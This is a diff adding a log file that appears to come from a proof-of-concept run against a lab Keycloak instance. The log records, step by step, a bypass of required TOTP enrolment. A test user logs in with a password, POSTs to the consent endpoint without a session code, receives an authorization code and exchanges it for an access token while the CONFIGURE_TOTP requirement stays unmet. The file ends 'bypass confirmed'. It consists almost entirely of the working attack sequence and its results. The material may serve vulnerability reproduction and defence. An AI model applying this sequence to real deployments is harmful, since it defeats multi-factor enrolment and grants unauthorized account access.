@@ -1,0 +1,16 @@
+image=quay.io/keycloak/keycloak@sha256:d4b6ba7b426d96b94d4b47d631d6eaa435c86a4857785491522aec92c51bc222 created=2026-12-15T15:54:07.035957354Z
+keycloak listening=http://172.31.2.11:34480
+setup: create realm=201
+setup: create client=201
+setup: create user requiredActions=['CONFIGURE_TOTP']=201
+baseline: TOTP credentials before login=0
+step1: GET authorization endpoint status=200
+step2: POST username/password status=200 url=http://172.31.2.11:34480/realms/tla-cve133221-realm/login-actions/required-action?execution=CONFIGURE_TOTP&client_id=tla-victim-app&tab_id=iEKksth7b3c&client_data=eyJydSI6Imh0dHA6Ly8xNzIuMzEuMi4xMTozNDk5OS9jYWxsYmFjayIsInJ0IjoiY29kZSJ9
+step3: pending required action page shown, execution=CONFIGURE_TOTP, inputs=["logout-sessions","totp","totpSecret","userLabel"]
+step4: POST consent without session_code -> http://172.31.2.11:34480/realms/tla-cve133221-realm/login-actions/consent?execution=CONFIGURE_TOTP&client_id=tla-victim-app&tab_id=iEKksth7b3c&client_data=eyJydSI6Imh0dHA6Ly8xNzIuMzEuMi4xMTozNDk5OS9jYWxsYmFjayIsInJ0IjoiY29kZSJ9
+step5: consent response status=302
+step6: Location=http://172.31.2.11:34999/callback?session_state=4386z_BqyjzDccRz0qcvUDEr&iss=http%3A%2F%2F172.31.2.11%3A34480%2Frealms%2Ftla-cve133221-realm&code=d8f1856e-3de2-7614-c991-2d510ec59ee8.4386z_BqyjzDccRz0qcvUDEr.c76d30a7-7127-4cbf-9699-e8bce8c60d79
+step7: authorization code exchange status=200
+step8: access token issued for username=victim acr=1
+step9: user requiredActions after bypass=["CONFIGURE_TOTP"] otp_credentials=0
+RESULT: bypass confirmed
